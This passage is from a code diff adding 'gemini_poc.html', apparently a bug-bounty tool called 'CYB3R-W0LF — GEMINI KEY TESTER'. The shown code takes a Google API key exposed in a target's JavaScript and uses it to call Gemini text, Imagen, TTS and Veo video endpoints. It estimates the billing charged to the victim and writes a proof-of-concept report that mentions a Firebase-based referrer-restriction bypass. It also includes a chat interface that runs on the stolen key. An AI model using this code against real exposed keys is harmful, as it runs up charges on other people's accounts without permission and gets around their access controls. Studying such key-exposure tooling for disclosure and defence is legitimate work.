+      addSysMsg(`Error: ${err}`);
+    }
+  } catch(e) {
+    typingEl.remove();
+    addSysMsg(`Error: ${e.message}`);
+  }
+
+  document.getElementById("send-btn").disabled = false;
+}
+
+function addUserMsg(text) {
+  const log  = document.getElementById("chat-log");
+  const wrap = document.createElement("div");
+  wrap.className = "chat-msg user";
+  wrap.innerHTML = `<span class="msg-label">You</span><div class="msg-bubble">${escHtml(text)}</div>`;
+  log.appendChild(wrap);
+  log.scrollTop = log.scrollHeight;
+}
+
+function addAssistantMsg(text) {
+  const log  = document.getElementById("chat-log");
+  const wrap = document.createElement("div");
+  wrap.className = "chat-msg assistant";
+  wrap.innerHTML = `<span class="msg-label">${selectedModel||"Gemini"}</span><div class="msg-bubble">${formatReply(text)}</div>`;
+  log.appendChild(wrap);
+  log.scrollTop = log.scrollHeight;
+}
+
+function addSysMsg(text) {
+  const log  = document.getElementById("chat-log");
+  const wrap = document.createElement("div");
+  wrap.className = "chat-msg system";
+  wrap.innerHTML = `<div class="msg-bubble">${escHtml(text)}</div>`;
+  log.appendChild(wrap);
+  log.scrollTop = log.scrollHeight;
+}
+
+function addTyping() {
+  const log  = document.getElementById("chat-log");
+  const wrap = document.createElement("div");
+  wrap.className = "chat-msg assistant";
+  wrap.innerHTML = `<span class="msg-label">${selectedModel||"Gemini"}</span>
+    <div class="typing-dots"><span></span><span></span><span></span></div>`;
+  log.appendChild(wrap);
+  log.scrollTop = log.scrollHeight;
+  return wrap;
+}
+
+function escHtml(s) {
+  return s.replace(/&/g,"&amp;").replace(/</g,"&lt;").replace(/>/g,"&gt;");
+}
+function formatReply(s) {
+  // Basic: escape HTML, preserve newlines, render inline code
+  let r = escHtml(s);
+  r = r.replace(/`([^`]+)`/g,"<code style='font-family:var(--mono);font-size:.82em;background:#1a1a1a;padding:1px 4px;border-radius:3px'>$1</code>");
+  r = r.replace(/\n/g,"<br>");
+  return r;
+}
+
+// ═══════════════════════════════════════════════════════════════
+// Capability Test
+// ═══════════════════════════════════════════════════════════════
+async function runCapTest() {
+  if (!currentKey) { alert("Authenticate a key first."); return; }
+  if (!logOpen) toggleLog();
+  const key = currentKey;
+  const caps = [];
+
+  const genUrl = (id, ver="v1beta") => {
+    if (bypassEndpoint) {
+      const v = bypassEndpoint.includes("v1alpha") ? "v1alpha" : "v1beta";
+      return `https://generativelanguage.googleapis.com/${v}/models/${id}:generateContent?key=${key}`;
+    }
+    return `https://generativelanguage.googleapis.com/${ver}/models/${id}:generateContent?key=${key}`;
+  };
+  const genHdrs = {"Content-Type":"application/json"};
+
+  log("", "");
+  log("head", `[CAP TEST] → ${key.slice(0,20)}…`);
+
+  // 1. Text gen
+  log("info", "[i] Text generation (gemini-2.5-flash)…");
+  try {
+    const r = await apiFetch(genUrl("gemini-2.5-flash"), {
+      method:"POST", headers:genHdrs,
+      body:JSON.stringify({contents:[{role:"user",parts:[{text:"Say exactly: GEMINI_ACCESS_CONFIRMED"}]}]})
+    });
+    const txt = r.json?.candidates?.[0]?.content?.parts?.[0]?.text || "";
+    if (r.ok && txt) {
+      log("ok",   `[+] Text generation      : OK — "${txt.slice(0,50)}"`);
+      caps.push({cap:"Text (Gemini 2.5 Flash)", unit:"~50 tok", cost:"~$0.000020"});
+    } else log("fail", `[-] Text generation      : ${getErrorReason(r.json)||r.status}`);
+  } catch(e) { log("fail", `[-] Text generation      : ${e.message}`); }
+
+  // 2. Image gen (Imagen 4)
+  log("info", "[i] Image generation (Imagen 4 Fast)…");
+  try {
+    const r = await apiFetch(`${BASE}/models/imagen-4.0-flash-001:predict?key=${key}`, {
+      method:"POST", headers:genHdrs,
+      body:JSON.stringify({instances:[{prompt:"a red circle"}],parameters:{sampleCount:1}})
+    });
+    if (r.ok) {
+      log("ok",   "[+] Image generation     : OK — Imagen 4 Fast accessible");
+      caps.push({cap:"Image (Imagen 4 Fast)", unit:"1 image", cost:"~$0.04"});
+    } else log("fail", `[-] Image generation     : ${getErrorReason(r.json)||r.status}`);
+  } catch(e) { log("fail", `[-] Image generation     : ${e.message}`); }
+
+  // 3. TTS single
+  log("info", "[i] TTS single speaker (gemini-2.5-flash-preview-tts)…");
+  try {
+    const r = await apiFetch(genUrl("gemini-2.5-flash-preview-tts"), {
+      method:"POST", headers:genHdrs,
+      body:JSON.stringify({contents:[{role:"user",parts:[{text:"Hello world"}]}],
+        generationConfig:{responseModalities:["AUDIO"],speechConfig:{voiceConfig:{prebuiltVoiceConfig:{voiceName:"Aoede"}}}}})
+    });
+    if (r.ok) {
+      log("ok",   "[+] TTS single           : OK");
+      caps.push({cap:"TTS single", unit:"~2 sec", cost:"~$0.00064"});
+    } else log("fail", `[-] TTS single           : ${getErrorReason(r.json)||r.status}`);
+  } catch(e) { log("fail", `[-] TTS single           : ${e.message}`); }
+
+  // 4. TTS multi
+  log("info", "[i] TTS multi-speaker…");
+  try {
+    const r = await apiFetch(genUrl("gemini-2.5-flash-preview-tts"), {
+      method:"POST", headers:genHdrs,
+      body:JSON.stringify({contents:[{role:"user",parts:[{text:"Speaker1: Hi! Speaker2: Hello!"}]}],
+        generationConfig:{responseModalities:["AUDIO"],speechConfig:{multiSpeakerVoiceConfig:{speakerVoiceConfigs:[
+          {speaker:"Speaker1",voiceConfig:{prebuiltVoiceConfig:{voiceName:"Aoede"}}},
+          {speaker:"Speaker2",voiceConfig:{prebuiltVoiceConfig:{voiceName:"Fenrir"}}}]}}}})
+    });
+    if (r.ok) {
+      log("ok",   "[+] TTS multi            : OK");
+      caps.push({cap:"TTS multi-speaker", unit:"~2 sec", cost:"~$0.00128"});
+    } else log("fail", `[-] TTS multi            : ${getErrorReason(r.json)||r.status}`);
+  } catch(e) { log("fail", `[-] TTS multi            : ${e.message}`); }
+
+  // 5. Video gen (Veo 3)
+  log("info", "[i] Video generation (Veo 3 Fast)…");
+  try {
+    const r = await apiFetch(`${BASE}/models/veo-3.0-fast-generate-preview:predictLongRunning?key=${key}`, {
+      method:"POST", headers:genHdrs,
+      body:JSON.stringify({instances:[{prompt:"a cat walking"}],parameters:{durationSeconds:5}})
+    });
+    if (r.ok) {
+      log("ok",   "[+] Video generation     : OK — Veo 3 operation started");
+      caps.push({cap:"Video (Veo 3 Fast)", unit:"5 sec", cost:"~$0.35"});
+    } else log("fail", `[-] Video generation     : ${getErrorReason(r.json)||r.status}`);
+  } catch(e) { log("fail", `[-] Video generation     : ${e.message}`); }
+
+  // Impact estimate
+  if (caps.length) {
+    log("", "");
+    log("head", "IMPACT ESTIMATE (billing)");
+    log("info", "─".repeat(52));
+    caps.forEach(c => log("ok", `  ${c.cap.padEnd(24)} ${c.unit.padEnd(12)} ${c.cost}`));
+    log("info", "─".repeat(52));
+    log("ok",  `[/] Ref: https://ai.google.dev/gemini-api/docs/pricing`);
+    lastCapResults = caps;
+  }
+}
+
+// ═══════════════════════════════════════════════════════════════
+// PoC Report
+// ═══════════════════════════════════════════════════════════════
+function saveReport() {
+  if (!currentKey) { alert("Authenticate a key first."); return; }
+  const ts = new Date().toISOString();
+  const shortKey = currentKey.slice(-8);
+  const lines = [
+    `# Gemini API Key Exposure — PoC Report`,
+    `Generated: ${ts}`,
+    ``,
+    `## Key Details`,
+    `- Key: \`${currentKey}\``,
+    `- GCP Project: \`${gcpProject ? "projects/"+gcpProject : "unknown"}\``,
+    ``,
+    `## Vulnerability`,
+    `Google API key with Gemini access exposed in target JS/source files.`,
+    ``,
+    `## Bypass Method`,
+    bypassEndpoint
+      ? `- Endpoint: \`${bypassEndpoint.split("?")[0]}\``
+      : `- Standard endpoint (/v1beta/models)`,
+    useFirebase ? `- Firebase AI Logic bypasses HTTP referrer restriction via firebasevertexai.googleapis.com` : "",
+    ``,
+    `## Capabilities Confirmed`,
+    ...(lastCapResults || []).map(c => `- ${c.cap}: ${c.cost}/unit`),
+    ``,
+    `## Impact`,
+    `Unauthorized AI generation costs incurred by target.`,
+    `Potential data exfiltration via /files endpoint if Gemini File API enabled.`,
+    ``,
+    `## Pricing Reference`,
+    `https://ai.google.dev/gemini-api/docs/pricing`,
+    ``,
+    `## Raw Scan Log`,
+    "```",
+    rawLog.slice(0, 4000),
+    "```",
+    ``,
+    `---`,
+    `*Generated by gemini_poc.html (CYB3R-W0LF)*`,
+  ];
+  const blob = new Blob([lines.join("\n")], {type:"text/markdown"});
+  const a = document.createElement("a");
+  a.href = URL.createObjectURL(blob);
+  a.download = `gemini_poc_${shortKey}_${Date.now()}.md`;
+  a.click();
+  log("ok", `[/] PoC report saved → gemini_poc_${shortKey}_*.md`);
+}
+
+// ═══════════════════════════════════════════════════════════════
+// Export chat
+// ═══════════════════════════════════════════════════════════════
+function exportChat() {
+  if (!conversation.length) { alert("No chat to export."); return; }
+  const lines = conversation.map(m =>
+    `[${m.role.toUpperCase()}]\n${m.parts?.[0]?.text||""}`
+  );
+  const blob = new Blob([lines.join("\n\n---\n\n")], {type:"text/plain"});
+  const a = document.createElement("a");
+  a.href = URL.createObjectURL(blob);
+  a.download = `gemini_chat_${Date.now()}.txt`;
+  a.click();
+}
+
+// ═══════════════════════════════════════════════════════════════
+// Clear all
+// ═══════════════════════════════════════════════════════════════
+function clearAll() {
+  currentKey = ""; gcpProject = ""; bypassEndpoint = ""; bypassHeaders = {};
+  useFirebase = false; conversation = []; selectedModel = ""; lastCapResults = null; rawLog = "";
+  document.getElementById("api-key").value = "";
+  document.getElementById("log-content").innerHTML =
+    '<span class="lc-info">[i] Cleared. Enter a new key.</span>\n';
+  document.getElementById("chat-log").innerHTML = `
+    <div class="empty-state" id="empty-state">
+      <div class="empty-icon">◈</div>
+      <div class="empty-text">Authenticate an API key to start chatting</div>
+    </div>`;
+  document.getElementById("model-list").innerHTML =
+    '<div style="padding:12px;font-size:.73rem;color:var(--muted);font-style:italic;">Authenticate to load models</div>';
+  setStatus("CYB3R-W0LF — GEMINI KEY TESTER", "");
+}
+
+// ═══════════════════════════════════════════════════════════════
+// Attach / Image placeholder handlers
+// ═══════════════════════════════════════════════════════════════
+function attachFile() { addSysMsg("File attach not yet implemented."); }
+function imagePrompt() {
+  const t = document.getElementById("user-input");
+  t.value = t.value ? t.value + "\n[Image]: " : "[Image]: ";
+  t.focus();
+  autoResize(t);
+}
+
+// ═══════════════════════════════════════════════════════════════
+// Textarea auto-resize
+// ═══════════════════════════════════════════════════════════════
+function autoResize(el) {
+  el.style.height = "auto";
+  el.style.height = Math.min(el.scrollHeight, 130) + "px";
+}
+</script>
+</body>
+</html>
